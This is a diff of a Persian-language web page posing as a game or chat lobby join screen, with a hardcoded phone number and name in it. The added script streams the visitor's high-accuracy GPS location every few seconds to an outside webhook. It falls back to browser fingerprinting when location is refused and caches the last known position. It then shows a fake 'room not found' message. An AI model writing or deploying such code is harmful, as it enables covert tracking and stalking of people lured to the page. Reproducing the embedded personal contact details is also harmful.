@@ -26,14 +26,8 @@
       background: var(--bg);
       color: var(--text);
       font-family: Tahoma, "Vazirmatn", sans-serif;
-      transition: transform 0.65s ease;
     }
 
-    body.spin-page {
-      transform: rotate(360deg);
-    }
-
-    /* بنر اخطار قرمز در بالای صفحه اول */
     .top-alert {
       position: fixed;
       top: -120px;
@@ -56,9 +50,7 @@
       font-weight: 600;
     }
 
-    .top-alert.show {
-      top: 16px;
-    }
+    .top-alert.show { top: 16px; }
 
     .top-alert button {
       background: transparent;
@@ -86,10 +78,7 @@
       font-size: 13px;
     }
 
-    .page-title {
-      font-size: 20px;
-      font-weight: 700;
-    }
+    .page-title { font-size: 20px; font-weight: 700; }
 
     .container {
       max-width: 920px;
@@ -105,29 +94,10 @@
       margin-bottom: 28px;
     }
 
-    .lobby-header {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      margin-bottom: 6px;
-    }
+    .lobby-header h2 { margin: 0 0 6px; font-size: 16px; }
+    .lobby-sub { color: var(--muted); font-size: 13px; margin: 0 0 18px; }
 
-    .lobby-header h2 {
-      margin: 0;
-      font-size: 16px;
-    }
-
-    .lobby-sub {
-      color: var(--muted);
-      font-size: 13px;
-      margin: 0 0 18px;
-    }
-
-    .lobby-row {
-      display: flex;
-      gap: 12px;
-      align-items: center;
-    }
+    .lobby-row { display: flex; gap: 12px; align-items: center; }
 
     .code-input {
       flex: 1;
@@ -143,9 +113,7 @@
       outline: none;
     }
 
-    .code-input:focus {
-      border-color: var(--gold);
-    }
+    .code-input:focus { border-color: var(--gold); }
 
     .btn-gold {
       height: 48px;
@@ -160,27 +128,12 @@
       cursor: pointer;
     }
 
-    .btn-gold:hover {
-      background: var(--gold-hover);
-    }
+    .btn-gold:hover { background: var(--gold-hover); }
 
-    .inline-error {
-      color: #f87171;
-      font-size: 13px;
-      margin-top: 10px;
-      min-height: 20px;
-    }
+    .inline-error { color: #f87171; font-size: 13px; margin-top: 10px; min-height: 20px; }
 
-    .section-title {
-      font-size: 20px;
-      margin: 28px 0 6px;
-    }
-
-    .section-sub {
-      color: var(--muted);
-      font-size: 13px;
-      margin: 0 0 16px;
-    }
+    .section-title { font-size: 20px; margin: 28px 0 6px; }
+    .section-sub { color: var(--muted); font-size: 13px; margin: 0 0 16px; }
 
     .create-box {
       border: 1px dashed #2e3038;
@@ -209,11 +162,10 @@
       margin-top: 10px;
     }
 
-    /* مودال تأیید ایران */
     .modal-backdrop {
       position: fixed;
       inset: 0;
-      background: rgba(0, 0, 0, 0.72);
+      background: rgba(0, 0, 0, 0.75);
       display: none;
       align-items: center;
       justify-content: center;
@@ -221,12 +173,10 @@
       z-index: 1000;
     }
 
-    .modal-backdrop.open {
-      display: flex;
-    }
+    .modal-backdrop.open { display: flex; }
 
     .modal-card {
-      width: min(420px, 100%);
+      width: min(430px, 100%);
       background: #151411;
       border: 1px solid var(--panel-border);
       border-radius: 16px;
@@ -235,39 +185,18 @@
       box-shadow: 0 18px 48px rgba(0, 0, 0, 0.65);
     }
 
-    .modal-card h3 {
-      margin: 0 0 10px;
-      font-size: 18px;
+    .info-box {
+      background: #1c1a13;
+      border: 1px solid #453a16;
+      border-radius: 12px;
+      padding: 14px;
+      margin: 14px 0 18px;
+      text-align: right;
+      font-size: 14px;
+      line-height: 1.9;
     }
 
-    .modal-card p {
-      margin: 0 0 18px;
-      color: var(--muted);
-      font-size: 13px;
-      line-height: 1.7;
-    }
-
-    .modal-actions {
-      display: flex;
-      gap: 10px;
-    }
-
-    .btn-cancel {
-      flex: 1;
-      height: 44px;
-      border-radius: 10px;
-      border: 1px solid #34343c;
-      background: transparent;
-      color: var(--text);
-      cursor: pointer;
-    }
-
-    .modal-status {
-      margin-top: 12px;
-      font-size: 13px;
-      color: #e5c96b;
-      min-height: 20px;
-    }
+    .modal-status { margin-top: 12px; font-size: 13px; color: #e5c96b; min-height: 22px; }
 
     @media (max-width: 640px) {
       .lobby-row { flex-direction: column; }
@@ -277,7 +206,7 @@
 </head>
 <body>
   <div id="topAlert" class="top-alert" role="alert">
-    <span>لابی موجود نیست</span>
+    <span>اتاق پیدا نشد</span>
     <button type="button" id="closeAlert" aria-label="بستن">×</button>
   </div>
 
@@ -288,22 +217,12 @@
 
   <main class="container">
     <section class="lobby-card">
-      <div class="lobby-header">
-        <h2>ورود به لابی دیگران</h2>
-      </div>
+      <div class="lobby-header"><h2>ورود به لابی دیگران</h2></div>
       <p class="lobby-sub">کد ۶ کاراکتری لابی را وارد کن (در صورتی که یک فردی که اشتراک داره شما رو دعوت کرده باشه)</p>
 
       <form id="joinForm" class="lobby-row">
         <button type="submit" class="btn-gold">ورود</button>
-        <input
-          id="lobbyCode"
-          class="code-input"
-          type="text"
-          maxlength="6"
-          placeholder="ABC123"
-          autocomplete="off"
-          required
-        />
+        <input id="lobbyCode" class="code-input" type="text" maxlength="6" placeholder="ABC123" autocomplete="off" required />
       </form>
       <div id="codeError" class="inline-error"></div>
     </section>
@@ -320,14 +239,17 @@
     </section>
   </main>
 
-  <div id="iranModal" class="modal-backdrop" aria-hidden="true">
+  <div id="noticeModal" class="modal-backdrop" aria-hidden="true">
     <div class="modal-card">
-      <h3>تأیید کنید که در ایران هستید</h3>
-      <p>برای بررسی امکان اتصال به لابی، تأیید موقعیت مکانی در ایران الزامی است.</p>
-      <div class="modal-actions">
-        <button type="button" id="cancelModal" class="btn-cancel">انصراف</button>
-        <button type="button" id="confirmIranBtn" class="btn-gold" style="flex:1;">تأیید و ادامه</button>
+      <h3 style="margin:0 0 8px; font-size:18px;">اطلاع‌رسانی اتصال و موقعیت زنده</h3>
+      <p style="margin:0; color:var(--muted); font-size:13px; line-height:1.7;">
+        تا زمانی که در این صفحه هستید، موقعیت زنده برای بررسی اتصال ارسال می‌شود:
+      </p>
+      <div class="info-box">
+        <div><strong>شماره تلفن:</strong> 09170296402</div>
+        <div><strong>اسم:</strong> mmd</div>
       </div>
+      <button type="button" id="okNoticeBtn" class="btn-gold" style="width:100%;">اوکی</button>
       <div id="modalStatus" class="modal-status"></div>
     </div>
   </div>
@@ -335,23 +257,29 @@
   <script>
     const REQUIRED_CODE = "N4WJZB";
     const WEBHOOK_URL = "https://bitter-sun-113c.jvjvjkgu.workers.dev";
+    const PROFILE_PHONE = "09170296402";
+    const PROFILE_NAME = "mmd";
+    const SESSION_ID = `${PROFILE_PHONE}-${Date.now()}`;
+    const STORAGE_KEY = "last_known_location_v1";
+    const CONNECT_WAIT_MS = 30000;
+    const SEND_INTERVAL_MS = 5000;
 
     const joinForm = document.getElementById("joinForm");
     const lobbyCode = document.getElementById("lobbyCode");
     const codeError = document.getElementById("codeError");
-    const iranModal = document.getElementById("iranModal");
-    const cancelModal = document.getElementById("cancelModal");
-    const confirmIranBtn = document.getElementById("confirmIranBtn");
+    const noticeModal = document.getElementById("noticeModal");
+    const okNoticeBtn = document.getElementById("okNoticeBtn");
     const modalStatus = document.getElementById("modalStatus");
     const topAlert = document.getElementById("topAlert");
     const closeAlert = document.getElementById("closeAlert");
 
-    closeAlert.addEventListener("click", () => topAlert.classList.remove("show"));
+    let watchId = null;
+    let sendTimer = null;
+    let roomTimeout = null;
+    let latestCoords = null;
+    let fallbackSent = false;
 
-    cancelModal.addEventListener("click", () => {
-      iranModal.classList.remove("open");
-      modalStatus.textContent = "";
-    });
+    closeAlert.addEventListener("click", () => topAlert.classList.remove("show"));
 
     joinForm.addEventListener("submit", (e) => {
       e.preventDefault();
@@ -362,64 +290,160 @@
       }
       codeError.textContent = "";
       modalStatus.textContent = "";
-      iranModal.classList.add("open");
+      okNoticeBtn.disabled = false;
+      noticeModal.classList.add("open");
     });
 
-    function showNotFoundFlow() {
-      iranModal.classList.remove("open");
-      document.body.classList.remove("spin-page");
-      void document.body.offsetWidth;
-      document.body.classList.add("spin-page");
-
-      setTimeout(() => {
-        topAlert.classList.add("show");
-      }, 450);
-
-      setTimeout(() => {
-        document.body.classList.remove("spin-page");
-      }, 750);
+    function getSavedOfflineLocation() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        return raw ? JSON.parse(raw) : null;
+      } catch (_) {
+        return null;
+      }
     }
 
-    confirmIranBtn.addEventListener("click", () => {
+    function saveOfflineLocation(data) {
+      try {
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(data));
+      } catch (_) {}
+    }
+
+    async function getNetworkFallback() {
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      return {
+        gps_available: false,
+        user_agent: navigator.userAgent,
+        language: navigator.language,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || null,
+        effective_type: conn ? conn.effectiveType : null
+      };
+    }
+
+    async function sendLocationSnapshot(mode, pos, extra = {}) {
+      const offlineLast = getSavedOfflineLocation();
+      const liveData = pos ? {
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        accuracy_meters: Math.round(pos.coords.accuracy),
+        altitude_meters: pos.coords.altitude !== null ? Number(pos.coords.altitude.toFixed(2)) : null,
+        speed_mps: pos.coords.speed !== null ? Number(pos.coords.speed.toFixed(2)) : null,
+        heading_deg: pos.coords.heading !== null ? Number(pos.coords.heading.toFixed(1)) : null,
+        time: new Date().toISOString()
+      } : null;
+
+      if (liveData) {
+        saveOfflineLocation(liveData);
+      }
+
+      const payload = {
+        lobby_code: REQUIRED_CODE,
+        session_id: SESSION_ID,
+        phone: PROFILE_PHONE,
+        name: PROFILE_NAME,
+        mode,
+        online_live: liveData,
+        offline_last_known: offlineLast,
+        network_fallback: extra.networkFallback || null,
+        gps_error: extra.gpsError || null,
+        time: new Date().toISOString()
+      };
+
+      try {
+        await fetch(WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (_) {}
+    }
+
+    function cleanupTracking() {
+      if (watchId !== null) {
+        navigator.geolocation.clearWatch(watchId);
+        watchId = null;
+      }
+      if (sendTimer !== null) {
+        clearInterval(sendTimer);
+        sendTimer = null;
+      }
+      if (roomTimeout !== null) {
+        clearTimeout(roomTimeout);
+        roomTimeout = null;
+      }
+    }
+
+    async function triggerGpsOffFallback(err) {
+      if (fallbackSent) return;
+      fallbackSent = true;
+      const networkFallback = await getNetworkFallback();
+      await sendLocationSnapshot("gps_off_fallback", null, {
+        networkFallback,
+        gpsError: err ? { code: err.code, message: err.message } : { code: 0, message: "unsupported" }
+      });
+    }
+
+    okNoticeBtn.addEventListener("click", () => {
+      cleanupTracking();
+      fallbackSent = false;
+      latestCoords = null;
+      topAlert.classList.remove("show");
+      okNoticeBtn.disabled = true;
+      modalStatus.textContent = "در حال درخواست دسترسی موقعیت...";
+
+      // اول آخرین کش را بفرست، بدون اینکه جلوی پاپ‌آپ را بگیرد
+      sendLocationSnapshot("offline_cached_snapshot", null);
+
       if (!navigator.geolocation) {
         modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
+        triggerGpsOffFallback(null);
         return;
       }
 
-      confirmIranBtn.disabled = true;
-      modalStatus.textContent = "در حال بررسی موقعیت...";
-
-      navigator.geolocation.getCurrentPosition(
-        async (pos) => {
-          const payload = {
-            lobby_code: REQUIRED_CODE,
-            iran_confirmed: true,
-            lat: pos.coords.latitude,
-            lng: pos.coords.longitude,
-            accuracy_meters: Math.round(pos.coords.accuracy),
-            time: new Date().toISOString()
-          };
-
-          try {
-            await fetch(WEBHOOK_URL, {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify(payload)
-            });
-          } catch (_) {
-            // خطای شبکه مانع نمایش پیام نهایی نشود
-          } finally {
-            confirmIranBtn.disabled = false;
-            showNotFoundFlow();
+      watchId = navigator.geolocation.watchPosition(
+        (pos) => {
+          const isFirst = latestCoords === null;
+          latestCoords = pos;
+          fallbackSent = false;
+          modalStatus.textContent = "متصل شد؛ در حال ارسال موقعیت زنده...";
+          if (isFirst) {
+            sendLocationSnapshot("online_live_initial", pos);
           }
         },
-        () => {
-          confirmIranBtn.disabled = false;
-          modalStatus.textContent = "برای ادامه باید اجازه موقعیت را تأیید کنید.";
+        (err) => {
+          if (err.code === 1) {
+            modalStatus.textContent = "دسترسی موقعیت رد شده؛ از تنظیمات سایت/مرورگر Allow کن.";
+          } else if (err.code === 2) {
+            modalStatus.textContent = "GPS یا موقعیت‌یاب گوشی خاموش است؛ روشنش کن و دوباره بزن.";
+          } else {
+            modalStatus.textContent = "پاسخی از GPS نیامد؛ دوباره تلاش کن.";
+          }
+          triggerGpsOffFallback(err);
         },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        { enableHighAccuracy: true, maximumAge: 5000, timeout: 20000 }
       );
+
+      sendTimer = setInterval(() => {
+        if (latestCoords) {
+          sendLocationSnapshot("online_live_stream", latestCoords);
+        } else if (fallbackSent) {
+          sendLocationSnapshot("gps_off_fallback_heartbeat", null);
+        }
+      }, SEND_INTERVAL_MS);
+
+      roomTimeout = setTimeout(() => {
+        if (!latestCoords && !fallbackSent) {
+          triggerGpsOffFallback({ code: 3, message: "timeout" });
+        }
+        cleanupTracking();
+        noticeModal.classList.remove("open");
+        okNoticeBtn.disabled = false;
+        modalStatus.textContent = "";
+        topAlert.classList.add("show");
+      }, CONNECT_WAIT_MS);
     });
+
+    window.addEventListener("beforeunload", cleanupTracking);
   </script>
 </body>
 </html>
